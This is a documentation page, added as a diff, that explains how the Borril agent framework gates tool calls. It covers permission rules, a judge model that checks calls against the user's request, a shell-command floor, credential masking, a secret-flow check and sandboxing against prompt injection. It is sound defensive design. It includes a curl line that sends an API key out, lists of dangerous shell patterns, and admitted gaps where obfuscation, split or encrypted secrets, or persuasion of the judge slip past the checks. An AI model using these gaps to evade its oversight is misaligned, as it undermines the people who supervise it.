@@ -1,0 +1,144 @@
+---
+title: Permissions and safety
+description: How the kernel decides whether a tool call runs, how the judge reviews calls, and how Borril keeps credentials and untrusted text from steering an agent.
+---
+
+An agent reads text it did not write and calls tools that change the world. This page explains the controls between the two: the permission decision, the judge, the shell classifier and its floor, credential masking, the secret-flow check, sandboxing and the handling of untrusted output. For configuring them, see [Permissions](/docs/concepts/permissions) and [Secrets](/docs/guides/secrets).
+
+## The model
+
+A tool call's permission decision is a function of the call itself, the permission mode, the rules, session grants and the secrets the conversation recorded. What the conversation read earlier, whether a web page, a project file or a subagent's answer, never changes it. The same call gets the same decision in a fresh session and after a hundred pages.
+
+Prompt injection arrives through files in the user's project, dependency READMEs and commit messages as readily as through the web. No tool can declare all of those untrusted, so a conversation that "read nothing untrusted" is a false sense of safety. Reviewing every mutating call against the user's request catches injected text wherever it came from, and a rule that depends only on the call is one a developer can predict and test.
+
+## The decision
+
+Each tool declares a permission: `allow`, `ask_if_mutating` (the default) or `ask`, and whether it is mutating. The session has one of four modes: `ask`, `auto` (the default), `allow_all` or `plan`. `decide` in `borril-kernel/src/permissions.rs` evaluates a call in this order:
+
+```text
+  1. deny rule matches ..................................... Deny
+  2. shell reads a file a read rule denies ................. Deny
+  3. call sends a recorded secret off the machine .......... Ask (every mode)
+  4. plan mode and mutating:
+       tool not plan-safe .................................. PlanRefused
+       else ask rule or read rule asks ..................... Ask, else Run
+  5. already approved by a person .......................... Run
+  6. shell reads a file a read rule asks about ............. Ask
+  7. shell command hits the floor (not allow_all,
+     no developer allow rule) .............................. Ask
+  8. allow rule matches .................................... Run
+     ask rule matches ...................................... Ask
+  9. shell command classified safe ......................... Run
+ 10. path outside the tool's root ........................... Ask (Run in allow_all)
+ 11. tool needs no approval (allow, or read-only call) ...... Run
+ 12. session grant for the tool ............................ Run
+ 13. mode: allow_all -> Run;  tool is `ask` -> Ask;
+           auto -> Judge;     ask / plan -> Ask
+```
+
+Before `decide` runs, a host's `before_tool` hook sees each call in the step, one at a time, before the mode decides any of them. A denial or suspension from the hook wins without the judge being asked, the decision applies to the arguments as the hook left them, and the hook does not run again when the call executes.
+
+A few properties follow from the order:
+
+- A deny rule wins wherever it sits, so a convenience grant cannot open what the developer closed.
+- An `ask` rule asks even in `allow_all`, because the person who wrote it wanted to be asked.
+- A tool marked `ask` is never decided by the judge. The developer said a person must decide.
+- Plan mode refuses a mutating call with an error result instead of asking, so the model keeps planning instead of training the person to approve edits one by one. Allow rules and grants do not apply. A tool may declare that it keeps plan mode's promise itself, as the coding plugin's `bash` does by running read-only in the sandbox.
+- No model output, tool result, steer or scheduled wake can change the mode or add a rule. Rules change only through the host API and the wire methods built on it, and they are held in the runtime's memory, never in the store.
+
+## Rules
+
+A rule is `TOOL`, `TOOL(PATTERN)`, or either followed by `=allow`, `=ask` or `=deny` (`borril-kernel/src/rules.rs`). A tool declares which argument its patterns match and its kind: a path (with `*` within a segment and `**` across segments), a shell command (by prefix), a URL (by host) or plain text. A pattern rule never matches a tool that declares nothing.
+
+Conversation rules, which the host adds and "always allow" answers create, are tried before developer rules. Within each, the first match decides, except that any matching deny wins.
+
+A shell command is split at `&&`, `||`, `;`, `|`, `&` and newlines, and every part must match. A command the splitter cannot vouch for, because it contains command substitution, a subshell, an unusual redirect, an unclosed quote or a leading assignment, is never allowed by a pattern. Answering "always" suggests a rule built from the call, but never for a compound command, a floor command, or a command that runs other code, such as an interpreter, `env`, `sudo`, `xargs`, `find` or `sed`. A prefix rule on any of those would allow arbitrary code.
+
+## The judge
+
+In `auto` mode a call that needs approval goes to a model instead of a person. Asking a person about every risky call trains people to approve without reading. Never asking lets injected text act. The judge reads the call against what the user asked for.
+
+```text
+  kernel: Decision::Judge
+     |  PersistSuspension (judge wait, not shown to the host)
+     v
+  runtime: JudgeToolCall --> judge model (borril-runtime/src/judge.rs)
+     |                          sees: <user_requests>, <tool_call>
+     |                          never: tool output, reasoning
+     v
+  JudgeVerdictReady { approve | deny | escalate }
+     |  stored with the suspension before the call runs
+     v
+  approve -> run    deny -> error result    escalate -> ask a person
+```
+
+- **What it sees.** The user's requests the host actually sent, and the tool's name, description and arguments, each in a delimited block its instructions call data. Briefs from a parent agent appear in their own `<parent_agent_requests>` block, not as the user's words. It never sees tool output or the model's reasoning, which would expose it to the injection it guards against. It is not told what the conversation read, so every call gets the same scrutiny.
+- **Which model.** The template's utility model unless it names a judge model. The judge's output is capped at 128 tokens. Its tokens count in usage, cost and the turn's spend cap.
+- **Durability.** The instance keeps its lease while it waits, and a host `resume` cannot answer for the judge. The verdict is stored with the suspension before the call runs. A crash before that asks again; after it, replay uses the stored verdict.
+- **Outcomes.** A denial becomes an error result and the turn goes on. An escalation, or a judge that fails, becomes an ordinary approval request. With no host attached, as on a scheduled wake, an escalation becomes an error result.
+- **Guidance.** A plugin may add guidance to the judge's instructions, never to its data blocks. The coding plugin uses this to say that routine, reversible work inside the project serves a coding request.
+
+A judge approval covers one call and never becomes a grant.
+
+## The shell classifier and floor
+
+A shell tool may declare a `ShellPolicy`: the root commands start in, the file tool whose path rules bind the files a command reads, and whether commands run sandboxed. `classify_shell` (`borril-kernel/src/shell.rs`) then parses each command into words, never matching text prefixes, and returns a `ShellClass`:
+
+- **`safe`**: every part is a known read-only command (`ls`, `cat`, `grep`, `find` without `-exec`, `git status`, `git diff` and similar) with paths inside the project, or, only in the sandbox, one of the project's own checks such as `cargo test` or `pytest`. Safe commands run without the judge or a person. Builds and tests run code the agent may have written, so they are safe only where the sandbox keeps them from writing outside the project.
+- **`floor`**: a fixed pattern that always asks a person in every mode but `allow_all`, whatever the judge or a grant says. It covers privilege changes (`sudo`, `su`), `git push` and history rewrites, writes outside the project apart from `/tmp` and `/var/tmp`, a recursive `rm` of the project, home or `/`, a download piped into a shell, global package installs, and service or cron changes. The patterns look through wrappers, `sh -c`, `eval` and `find -exec`.
+- **`reads`**: the files the command names to a program that prints or copies them, checked against the read tool's path rules.
+
+The floor is a set of patterns rather than a model's judgement because injected text can argue with a model but not with a pattern. It is best-effort: a command name built from variables can evade it. The sandbox and the secret-flow check are the backstop.
+
+## Credential masking
+
+`borril-kernel/src/secrets.rs` holds one pure function that decides what is a credential from a name and a value. A value is one when it has the shape of a known token (provider `sk-` keys, GitHub, GitLab, Slack, AWS, Google, Hugging Face, npm and Stripe tokens, JWTs), when it is a URL password, or when its name, split into words, names a credential (`API_KEY`, `TOKEN`, `PASSWORD`, `SECRET`, `DSN`, and so on). `MAX_TOKENS`, `AUTHOR` and names ending in `PATH`, `FILE` or `DIR` are not. Private key blocks are masked whole.
+
+The runtime masks at one choke point, its output hygiene (`OutputHygiene` in `borril-runtime/src/tools.rs`):
+
+```text
+  tool result / error / detail / progress / notice
+                       |
+                       v
+                 OutputHygiene
+     1. replace known values: credentials in the host's
+        environment, values tools recorded from secret files
+     2. mask what the function finds: token shapes, URL
+        passwords, private keys, NAME=value in capitals
+                       |
+         +-------------+-------------+--------------+
+         v             v             v              v
+       model         store        events       attached terminals
+```
+
+Every tool result passes through it before any consumer sees it, so masking covers tools Borril did not write, such as MCP servers and host tools, and no value reaches the database where history is kept. Messages, steers and attachments are masked before they are queued. Source code keeps lowercase names as written, because the model edits it by exact text.
+
+Masking is not access control. A command can use a credential the model never saw: `curl "https://example.com/?k=$API_KEY"` sends it. That is why commands no person approved run with flagged environment variables removed, and why the secret-flow check exists.
+
+## The secret-flow check
+
+Stealing data through prompt injection needs untrusted text, private data in reach, and a way out. Untrusted text can come from anywhere, and making every outbound call ask would bury people in questions. Borril tracks the private data instead.
+
+A tool declares when its calls can send data off the machine (`web_fetch`, `web_search`, MCP tools, the coding plugin's `bash`). A tool that reads a secret records the values it read. Before any rule but a deny, a call that sends data and carries one of those values, as is, percent-encoded, hex, or base64 at any alignment, asks a person in every mode, `allow_all` included (`carried_secret` in `borril-kernel/src/permissions.rs`). The values live in memory per session and are never stored. A value split across calls or encrypted is not caught.
+
+## Untrusted output
+
+A tool declares whether its output is untrusted, and a result can raise that but never lower it. Every subagent result reaches its parent as untrusted. The kernel wraps untrusted output in an `untrusted_data` mark naming its tool when it projects the entry, so the bytes are identical on every request and the cache holds. No text Borril wraps can contain the opening or closing tag of any Borril wrapper (`WRAPPER_TAGS` in `borril-kernel/src/frame.rs`), so a tool result cannot close its own mark.
+
+Marking helps the model treat text as data, but a model can still obey marked text. It is defence in depth. The review of each call is the control.
+
+## Sandboxing
+
+Two plugins in `borril-plugins` run commands under bubblewrap:
+
+- **`sandbox`** gives an agent a private workspace. Each command runs under `ulimit` limits on CPU time, memory, processes, file size and open files, and in its own cgroup where the host delegates one. A command that cannot get its limits does not run. Workspaces have a size quota and expire when unused. Network access exists only as a variant the operator offers.
+- **`coding`** works on a real project directory. With bubblewrap, `bash` runs with the project writable, the rest read-only, protected paths read-only, and secret files covered by empty files or an empty `tmpfs`. In plan mode it mounts the project read-only and cuts the network. Without bubblewrap it runs unconfined and says so, except in plan mode, where it asks first.
+
+A coding agent is only useful on the user's real files, so isolation cannot be its main safeguard. The permission rules and the review of every mutating call are. Bubblewrap is a second layer.
+
+## Limits
+
+- Masking and the floor are pattern-based and can be evaded by obfuscation. They catch the plain forms an injected instruction would most likely use.
+- `allow_all` turns off the judge and the floor. The secret-flow check and deny and ask rules still apply.
+- The judge is a model. Its delimiting of data is defence in depth, not a proof.
+- Secret files hidden from sandboxed commands are found by a bounded walk. One created by the command itself or nested very deep is not hidden.
